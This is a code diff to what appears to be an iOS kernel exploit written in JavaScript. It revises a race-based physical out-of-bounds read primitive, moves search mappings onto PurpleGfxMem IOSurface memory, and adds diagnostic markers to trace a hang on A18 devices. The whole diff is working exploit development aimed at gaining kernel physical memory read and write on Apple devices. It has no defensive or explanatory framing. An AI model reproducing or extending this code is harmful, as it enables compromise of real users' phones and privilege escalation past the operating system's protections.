@@ -782,18 +782,29 @@
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
     uwrite64(buffer, random_marker);
 
-    // Set up for free thread OVERWRITE
+    // Signal free thread to OVERWRITE pc_address with MO pages
     uwrite64(target_object_sync_ptr, mo);
     uwrite64(target_object_offset_sync_ptr, mo_offset);
-    uwrite64(iov + 0x00n, pc_address + 0x3f00n);
-    uwrite64(iov + 0x08n, offset + size);
-
-    // Signal free thread and immediately try pwritev (race window)
     uwrite64(race_sync_ptr, 1n);
-    let w = pwritev(read_fd, iov, 1n, 0x3f00n);
 
-    // Wait for free thread to finish
+    // Wait for free thread OVERWRITE to complete
     cmp8_wait_for_change(race_sync_ptr, 1);
+
+    // MO pages are now at pc_address — try to read
+    let read_addr = pc_address + 0x3f00n + offset;
+    let marker = 0n;
+
+    // Method 1: pread from file descriptor (fd was mmap'd to pc_address before)
+    let r = pread(read_fd, buffer, size, 0x3f00n + offset);
+    if (r > 0n) {
+      marker = uread64(buffer);
+    }
+
+    // Method 2: If pread didn't get interesting data, try direct read
+    if (marker == random_marker || marker == 0n) {
+      // This may hang — if so, we need the pwritev approach
+      marker = uread64(read_addr);
+    }
 
     // Restore pc_address to original mapping
     kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
@@ -802,19 +813,9 @@
       exit(0n);
     }
 
-    // Read result — try pread from file, then direct read
-    let marker = 0n;
-    if (w == 0xFFFFFFFFFFFFFFFFn) {
-      let r = pread(read_fd, buffer, size, 0x3f00n + offset);
-      marker = uread64(buffer);
-    } else {
-      marker = uread64(pc_address + 0x3f00n + offset);
-    }
-
     uwrite64(_marker_surface + 0x3F28n, marker);
     uwrite64(_marker_surface + 0x3F30n, marker);
     uwrite64(buffer, marker);
-
     uwrite64(target_object_sync_ptr, 0n);
 
     if (marker != random_marker && marker != 0n) {
@@ -1152,8 +1153,23 @@
         }
       }
       let search_mappings = [];
+      let search_surfaces = [];
       for (let s = 0n; s < n_of_search_mappings; s++) {
-        let search_mapping_address = malloc(search_mapping_size);
+        // Use PurpleGfxMem for search_mapping — GPU-shared physical pages
+        let sm_dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
+        let sm_cfnum = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(search_mapping_size));
+        CFDictionarySetValue(sm_dict, kIOSurfaceAllocSize, sm_cfnum);
+        CFDictionarySetValue(sm_dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), create_cfstring(get_cstring("PurpleGfxMem")));
+        let sm_surface = IOSurfaceCreate(sm_dict);
+        CFRelease(sm_dict);
+        let search_mapping_address = 0n;
+        if (sm_surface != 0n) {
+          search_mapping_address = IOSurfaceGetBaseAddress(sm_surface);
+          search_surfaces.push(sm_surface);
+        } else {
+          search_mapping_address = malloc(search_mapping_size);
+          search_surfaces.push(0n);
+        }
         for (let k = 0n; k < search_mapping_size; k += PAGE_SIZE) {
           uwrite64(search_mapping_address + k, random_marker);
         }
@@ -1211,7 +1227,10 @@
           exit(0n);
         }
         uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
-        surface_mlock(search_mapping_address, search_mapping_size);
+        // PurpleGfxMem pages are already GPU-managed, skip surface_mlock
+        if (search_surfaces[s] == 0n) {
+          surface_mlock(search_mapping_address, search_mapping_size);
+        }
         // DIAG: check if IOSurfacePrefetchPages changes page content
         let post_mlock_val = uread64(search_mapping_address);
         uwrite64(_marker_surface + 0x3F50n, post_mlock_val); // DIAG: post-mlock value
@@ -1245,7 +1264,12 @@
       sockets_release();
       for (let s = 0n; s < n_of_search_mappings; s++) {
         let search_mapping_address = search_mappings.pop();
-        kr = mach_vm_deallocate(mach_task_self(), search_mapping_address, search_mapping_size);
+        let sm_surf = search_surfaces.pop();
+        if (sm_surf != 0n) {
+          CFRelease(sm_surf); // PurpleGfxMem — release surface
+        } else {
+          kr = mach_vm_deallocate(mach_task_self(), search_mapping_address, search_mapping_size);
+        }
       }
       if (is_a18_devices) {
         surface_munlock(wired_mapping, wired_mapping_size);
@@ -1259,6 +1283,54 @@
     let read_buffer = calloc(1n, oob_size);
     let write_buffer = calloc(1n, oob_size);
     initialize_physical_read_write(n_of_oob_pages * PAGE_SIZE);
+
+    // === DIAG: PurpleGfxMem hang diagnosis ===
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463100000000n); // "PGF1" - start
+
+    // Step 1: Create dictionary
+    let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463200000000n); // "PGF2" - dict created
+
+    // Step 2: Set alloc size
+    let test_size = 0x4000n; // 1 page
+    let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(test_size));
+    CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463300000000n); // "PGF3" - size set
+
+    // Step 3: Set PurpleGfxMem region
+    let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
+    CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463400000000n); // "PGF4" - region set
+
+    // Step 4: IOSurfaceCreate — this is where it likely hangs
+    let surface = IOSurfaceCreate(dict);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463500000000n); // "PGF5" - surface created
+
+    CFRelease(dict);
+    if (surface == 0n) {
+      LOG("[-] PurpleGfxMem IOSurfaceCreate returned NULL");
+    } else {
+      let base = IOSurfaceGetBaseAddress(surface);
+      LOG("[+] PurpleGfxMem base: " + base.hex());
+      uwrite64(_marker_surface + 0x3F28n, base);
+    }
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463600000000n); // "PGF6" - done
+
+    // === END DIAG ===
+
+    // Also test: simple IOSurface (no PurpleGfxMem) to confirm that works
+    uwrite64(_marker_surface + 0x3F08n, 0x5453543100000000n); // "TST1"
+    let test_buf = malloc(test_size);
+    let test_dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
+    let test_cfnum = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(test_size));
+    CFDictionarySetValue(test_dict, kIOSurfaceAllocSize, test_cfnum);
+    let test_addr_num = CFNumberCreate(kCFAllocatorDefault, 11n, get_bigint_addr(test_buf));
+    CFDictionarySetValue(test_dict, create_cfstring(get_cstring("IOSurfaceAddress")), test_addr_num);
+    let test_surface = IOSurfaceCreate(test_dict);
+    uwrite64(_marker_surface + 0x3F08n, 0x5453543200000000n); // "TST2" - simple surface done
+    CFRelease(test_dict);
+
+    LOG("[i] PurpleGfxMem diag complete, entering pe_v2 scan loop");
     let getsockopt_read_length = 32n;
     let getsockopt_read_data = calloc(1n, getsockopt_read_length);
     let wired_mapping_entry_size = PAGE_SIZE;
@@ -1395,6 +1467,31 @@
     uwrite64(_marker_surface + 0x3F08n, 0x5045303100000000n); // "PE01\0\0\0\0"
     let device_machine = get_device_machine();
     uwrite64(_marker_surface + 0x3F08n, 0x5045303200000000n); // "PE02\0\0\0\0"
+
+    // === DIAG: PurpleGfxMem hang diagnosis (before device check) ===
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463100000000n); // "PGF1"
+    let diag_dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463200000000n); // "PGF2"
+    let diag_size = 0x4000n;
+    let diag_cfnum = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(diag_size));
+    CFDictionarySetValue(diag_dict, kIOSurfaceAllocSize, diag_cfnum);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463300000000n); // "PGF3"
+    let diag_region = create_cfstring(get_cstring("PurpleGfxMem"));
+    CFDictionarySetValue(diag_dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), diag_region);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463400000000n); // "PGF4"
+    let diag_surface = IOSurfaceCreate(diag_dict);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463500000000n); // "PGF5"
+    if (diag_surface != 0n) {
+      let diag_base = IOSurfaceGetBaseAddress(diag_surface);
+      LOG("[+] PurpleGfxMem base: " + diag_base.hex());
+      uwrite64(_marker_surface + 0x3F28n, diag_base);
+    } else {
+      LOG("[-] PurpleGfxMem IOSurfaceCreate returned NULL");
+    }
+    CFRelease(diag_dict);
+    uwrite64(_marker_surface + 0x3F08n, 0x5047463600000000n); // "PGF6"
+    // === END DIAG ===
+
     if (strstr(device_machine, get_cstring("iPhone17,")) != 0n) {
       LOG("[+] Running on A18 Devices");
       is_a18_devices = true;
